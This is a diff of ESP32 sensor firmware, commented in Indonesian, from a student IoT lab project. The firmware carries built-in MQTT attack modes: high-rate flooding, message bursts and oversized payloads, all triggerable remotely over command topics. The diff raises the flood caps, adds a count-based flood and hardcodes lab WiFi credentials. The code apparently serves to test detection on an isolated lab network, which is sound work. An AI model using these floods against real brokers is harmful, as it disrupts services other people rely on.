@@ -1,35 +1,12 @@
 /*
  * ================================================================
- *  MINT — Node 2 : JARAK (ESP32 DevKit V1 + HC-SR04) [FIRMWARE v9.3.1-ATK]
+ *  MINT — Node 2 : JARAK (ESP32 DevKit V1 + HC-SR04) [FIRMWARE v9.3.3-ATK]
  * ----------------------------------------------------------------
  *  Topik data   : iot/jarak  -> {"device":"ESP32-2","sensor":"HC-SR04",
  *                                "jarak_cm":45.2,"event":"heartbeat","ts":123}
  *  Topik status : iot/jarak/status -> "online" (retain) / "offline" (LWT)
  *  IP statis    : 192.168.7.103  (registry devices.json v9)
  *  Broker       : 192.168.7.101 : 1883 (laptop server, Mosquitto)
- *
- *  v9.3.1-ATK — MODE SERANGAN DARI NODE (porting dari Node 1 v9.3-ATK):
- *   - Skenario S1/S2/S3 (dan S4 per-node) bisa dijalankan LANGSUNG dari
- *     perangkat ini — melengkapi jobdesk Tabel 3.2 proposal & deliverable (b).
- *   - Pemicu: Serial Monitor 115200 (line ending = Newline) ATAU topik
- *     perintah MQTT  iot/cmd/jarak  (node ini)  dan  iot/cmd/all  (semua).
- *   - Pengaman: durasi maks 300 dtk, perintah ditolak saat MQTT putus,
- *     payload serangan bertanda "atk":1 (filter Wireshark mqtt contains "atk":1).
- *   - Parameter default sama persis scripts/attack_sim.py (threshold tidak berubah).
- *
- *  Perilaku publish NORMAL (sesuai proposal, smart door lock):
- *   - EVENT: kirim saat jarak < 50 cm ("pintu_buka") atau berubah >10 cm
- *   - HEARTBEAT: tiap 10 dtk walau tidak ada kejadian (baseline v9,
- *     selaras devices.json interval_s=10 dan kalibrasi threshold)
- *
- *  PERBAIKAN v9.1 (dipertahankan):
- *   1. IP statis .103 SESUAI devices.json (firmware lama memakai IP
- *      lain -> ping dashboard gagal -> node tampak OFFLINE).
- *   2. Heartbeat TETAP dikirim walau sensor gagal baca (jarak_cm=-1,
- *      event "sensor_error") supaya status node jelas di dashboard.
- *   3. Fallback DHCP bila IP statis gagal + WiFi.setSleep(false).
- *   4. Self-healing: WiFi >60 dtk -> reconnect; MQTT >5 menit -> restart.
- *   5. Interval/event = baseline kalibrasi threshold v9.
  *
  *  Wiring HC-SR04:
  *    VCC  -> VIN (5V)   <-- HC-SR04 butuh 5V agar ukurannya stabil
@@ -42,9 +19,9 @@
  * ================================================================
  */
 
-// ---------------------- KONFIGURASI (EDIT INI) ----------------------
-const char* WIFI_SSID  = "MINT-LAB";       // <-- GANTI: nama WiFi lab
-const char* WIFI_PASS  = "mintlab2026";    // <-- GANTI: password WiFi lab
+// ---------------------- KONFIGURASI ----------------------
+const char* WIFI_SSID  = "Kelompok7PBL";       // <-- GANTI: nama WiFi lab
+const char* WIFI_PASS  = "12341234";    // <-- GANTI: password WiFi lab
 
 IPAddress NODE_IP  (192, 168, 7, 103);     // ESP32-2 (devices.json)
 IPAddress NODE_GW  (192, 168, 7, 1);
@@ -70,8 +47,12 @@ const uint8_t PIN_ECHO = 18;               // lewat pembagi tegangan!
 const uint8_t PIN_LED  = 2;
 
 // ------------------- konfigurasi mode serangan ----------------------
-const uint16_t ATK_MAX_DURASI = 300;         // detik — batas etika uji
-const uint16_t ATK_RATE_MAX   = 500;         // msg/dtk maksimum
+const uint16_t ATK_MAX_DURASI = 600;         // detik — batas etika uji (v9.3.3)
+const uint16_t ATK_RATE_MAX   = 1000;        // msg/dtk maksimum (laju nyata
+                                            // ESP32 ±200-400/dtk; 1000 = penuh)
+const uint16_t ATK_S2_BURST_DEF = 50;        // S2: pesan per gelombang burst
+const uint16_t ATK_S2_BURST_MAX = 2000;      // S2: maks pesan per gelombang
+const uint32_t ATK_MAX_JUMLAH   = 500000UL;  // S1N: maks total pesan sekali jalan
 const uint16_t ATK_S3_KB_DEF  = 8;           // node tanpa PSRAM: 8 KB/pesan
 const size_t   ATK_BUF        = 9 * 1024;    // buffer MQTT (8 KB + header)
 // ---------------------------------------------------------------------
@@ -96,6 +77,8 @@ uint16_t atk_rate = 100, atk_kb = ATK_S3_KB_DEF;
 uint32_t atk_kirim = 0, atk_gagal = 0;
 uint16_t atk_burstSisa = 0;      // sisa pesan pada burst S2 yang berjalan
 uint32_t atk_burstBerikut = 0;   // waktu mulai burst S2 berikutnya
+uint16_t atk_burstN       = ATK_S2_BURST_DEF; // S2: besar burst aktif (v9.3.3)
+uint32_t atk_target       = 0;   // S1N: 0 = mode durasi; >0 = target pesan
 String   atk_payload;            // payload S3 (dibangun sekali di awal)
 
 // statistik serangan terakhir (ditampilkan perintah STATUS)
@@ -197,8 +180,8 @@ void rawatKoneksi() {
   mqtt.loop();       // juga memproses pesan masuk topik perintah
 }
 
-/* ==================== BLOK SERANGAN (v9.3.1-ATK) ====================
- * Porting dari Node 1 v9.3-ATK; parameter & pengaman identik.        */
+/* ==================== BLOK SERANGAN (v9.3.3-ATK) ====================
+ * Porting dari Node 1 v9.3.3-ATK; parameter & pengaman identik.        */
 
 const char* namaMode() {
   switch (mode) {
@@ -227,7 +210,7 @@ void tampilkanStatus() {
   Serial.printf("Terakhir : %s — %lu terkirim, %lu gagal, %lu dtk\n",
                 st_nama.c_str(), (unsigned long)st_kirim,
                 (unsigned long)st_gagal, (unsigned long)st_durasi);
-  Serial.println("Perintah : S1 [dtk] [rate] | S2 [dtk] | S3 [dtk] [KB] |");
+  Serial.println("Perintah : S1 [dtk] [rate] | S1N [jumlah] [rate] | S2 [dtk] [burst] | S3 [dtk] [KB] |");
   Serial.println("           S4 [dtk] [rate] | NORMAL | STATUS");
   Serial.println("           (Serial Monitor ini / topik iot/cmd/jarak /");
   Serial.println("            iot/cmd/all)");
@@ -235,7 +218,7 @@ void tampilkanStatus() {
 }
 
 void mulaiSerangan(ModeSerangan m, uint16_t dtk, uint16_t rate, uint16_t kb,
-                   const char* nama) {
+                   uint32_t jumlah, uint16_t burst, const char* nama) {
   if (!mqtt.connected()) {
     Serial.println("[ATK] DITOLAK — MQTT belum tersambung, perintah diabaikan");
     return;
@@ -244,6 +227,9 @@ void mulaiSerangan(ModeSerangan m, uint16_t dtk, uint16_t rate, uint16_t kb,
   if (dtk > ATK_MAX_DURASI) dtk = ATK_MAX_DURASI;   // pengaman etika
   if (rate < 1)             rate = 1;
   if (rate > ATK_RATE_MAX)  rate = ATK_RATE_MAX;
+  if (burst < 1)                burst = ATK_S2_BURST_DEF;
+  if (burst > ATK_S2_BURST_MAX) burst = ATK_S2_BURST_MAX;
+  if (jumlah > ATK_MAX_JUMLAH)  jumlah = ATK_MAX_JUMLAH;
 
   mode        = m;
   atk_t0      = millis();
@@ -253,7 +239,9 @@ void mulaiSerangan(ModeSerangan m, uint16_t dtk, uint16_t rate, uint16_t kb,
   atk_kirim   = 0;
   atk_gagal   = 0;
   atk_lastMsg = 0;
-  atk_burstSisa    = (m == MD_BURST) ? 50 : 0;  // burst pertama langsung
+  atk_burstN       = burst;               // v9.3.3: besar burst diatur
+  atk_target       = jumlah;              // v9.3.3: S1N (>0 = target pesan)
+  atk_burstSisa    = (m == MD_BURST) ? burst : 0;  // burst pertama langsung
   atk_burstBerikut = 0;
 
   if (m == MD_OVERSIZE) {          // bangun payload besar SEKALI di awal
@@ -268,6 +256,10 @@ void mulaiSerangan(ModeSerangan m, uint16_t dtk, uint16_t rate, uint16_t kb,
   Serial.printf("[ATK]  MULAI %s — %u dtk", nama, (unsigned)dtk);
   if (m == MD_BANJIR)   Serial.printf(" @ %u msg/dtk", (unsigned)rate);
   if (m == MD_OVERSIZE) Serial.printf(" @ %u KB/pesan", (unsigned)kb);
+  if (atk_target > 0) Serial.printf(" — target %lu pesan",
+                                    (unsigned long)atk_target);
+  if (m == MD_BURST)  Serial.printf(" — %u pesan/gelombang",
+                                    (unsigned)atk_burstN);
   Serial.println();
   Serial.println("[ATK]  HANYA utk jaringan lab terisolasi MINT (etika uji)");
   Serial.println("[ATK]  Otomatis berhenti & kembali NORMAL saat selesai.");
@@ -315,6 +307,10 @@ void kirimPesanSerangan() {
 /* S1 / S4 : flooding dengan rate konstan */
 void loopBanjir() {
   uint32_t kini = millis();
+  if (atk_target > 0 && atk_kirim + atk_gagal >= atk_target) {
+    selesaiSerangan();                   // S1N: jumlah pesan tercapai
+    return;
+  }
   if (kini - atk_t0 >= atk_dur) { selesaiSerangan(); return; }
   uint32_t jeda = 1000UL / atk_rate;
   if (jeda == 0) jeda = 1;
@@ -324,7 +320,7 @@ void loopBanjir() {
   }
 }
 
-/* S2 : 50 pesan kilat lalu jeda acak 5-15 dtk, berulang s.d. durasi habis */
+/* S2 : burst N pesan kilat lalu jeda acak 5-15 dtk, berulang s.d. durasi habis */
 void loopBurst() {
   uint32_t kini = millis();
   if (kini - atk_t0 >= atk_dur) { selesaiSerangan(); return; }
@@ -332,9 +328,9 @@ void loopBurst() {
     kirimPesanSerangan();
     if (--atk_burstSisa == 0)
       atk_burstBerikut = kini + random(5000, 15000);
-    delay(2);                            // ledakkan 50 pesan secepatnya
+    delay(2);                            // ledakkan burst secepatnya
   } else if (atk_burstBerikut != 0 && kini >= atk_burstBerikut) {
-    atk_burstSisa    = 50;
+    atk_burstSisa    = atk_burstN;
     atk_burstBerikut = 0;
   }
 }
@@ -383,21 +379,29 @@ void jalankanPerintah(String cmd, const char* sumber) {
     else Serial.println("[CMD] node memang sudah NORMAL");
   } else if (kode == "S1") {
     mulaiSerangan(MD_BANJIR, (a1 > 0) ? a1 : 60, (a2 > 0) ? a2 : 100,
-                  0, "S1 high-frequency publish (flooding)");
+                  0, 0, ATK_S2_BURST_DEF,
+                  "S1 high-frequency publish (flooding)");
+  } else if (kode == "S1N") {
+    uint32_t jumlah = (a1 > 0) ? (uint32_t)a1 : 10000UL;  // total pesan
+    uint16_t rt     = (a2 > 0) ? (uint16_t)a2 : 100;      // msg/dtk
+    uint16_t dtk    = (uint16_t)(jumlah / rt + 15);       // jendela+margin
+    mulaiSerangan(MD_BANJIR, dtk, rt, 0, jumlah, ATK_S2_BURST_DEF,
+                  "S1N flooding berbasis jumlah paket");
   } else if (kode == "S4") {
     mulaiSerangan(MD_BANJIR, (a1 > 0) ? a1 : 10, (a2 > 0) ? a2 : 50,
-                  0, "S4 flooding topik node ini");
+                  0, 0, ATK_S2_BURST_DEF, "S4 flooding topik node ini");
   } else if (kode == "S2") {
-    mulaiSerangan(MD_BURST, (a1 > 0) ? a1 : 90, 0, 0,
-                  "S2 message burst (50 pesan, jeda acak 5-15 dtk)");
+    mulaiSerangan(MD_BURST, (a1 > 0) ? a1 : 90, 0, 0, 0,
+                  (a2 > 0) ? a2 : ATK_S2_BURST_DEF,
+                  "S2 message burst (jeda acak 5-15 dtk)");
   } else if (kode == "S3") {
     uint16_t kb = (a2 > 0) ? a2 : ATK_S3_KB_DEF;
     if (kb > (ATK_BUF / 1024) - 1) kb = (ATK_BUF / 1024) - 1;  // muat buffer
     mulaiSerangan(MD_OVERSIZE, (a1 > 0) ? a1 : 60, 0, kb,
-                  "S3 payload abnormal / oversized");
+                  0, ATK_S2_BURST_DEF, "S3 payload abnormal / oversized");
   } else {
     Serial.println("[CMD] tidak dikenal. Yang valid: STATUS | NORMAL | "
-                   "S1 [dtk] [rate] | S2 [dtk] | S3 [dtk] [KB] | "
+                   "S1 [dtk] [rate] | S1N [jumlah] [rate] | S2 [dtk] [burst] | S3 [dtk] [KB] | "
                    "S4 [dtk] [rate]");
   }
 }
@@ -432,7 +436,8 @@ void kirimEvent(const char* jenis, float jarak) {
   p += ",\"event\":\"" + String(jenis) + "\"";
   p += ",\"ts\":" + String(millis() / 1000) + "}";
   bool ok = mqtt.publish(TOPIC_DATA, p.c_str());
-  Serial.println("[PUBLISH:" + String(jenis) + "] " + p + (ok ? "" : " (GAGAL)"));
+  // Keterangan di Serial Monitor: tampilkan jarak saja (bukan status buka/tutup pintu)
+  Serial.println("[PUBLISH] jarak_cm=" + String(jarak, 1) + (ok ? "" : " (GAGAL)"));
   setLED(false); delay(60); setLED(true);
 }
 
@@ -481,8 +486,8 @@ void setup() {
   mqtt.setCallback(saatPerintahMasuk);         // topik perintah aktif
 
   Serial.println();
-  Serial.println("[v9.3.1-ATK] Firmware node 2 siap. Perintah serangan:");
-  Serial.println("           S1 [dtk] [rate] | S2 [dtk] | S3 [dtk] [KB] |");
+  Serial.println("[v9.3.3-ATK] Firmware node 2 siap. Perintah serangan:");
+  Serial.println("           S1 [dtk] [rate] | S1N [jumlah] [rate] | S2 [dtk] [burst] | S3 [dtk] [KB] |");
   Serial.println("           S4 [dtk] [rate] | NORMAL | STATUS");
   Serial.println("           (Serial Monitor ini, atau topik iot/cmd/*)");
   Serial.println();
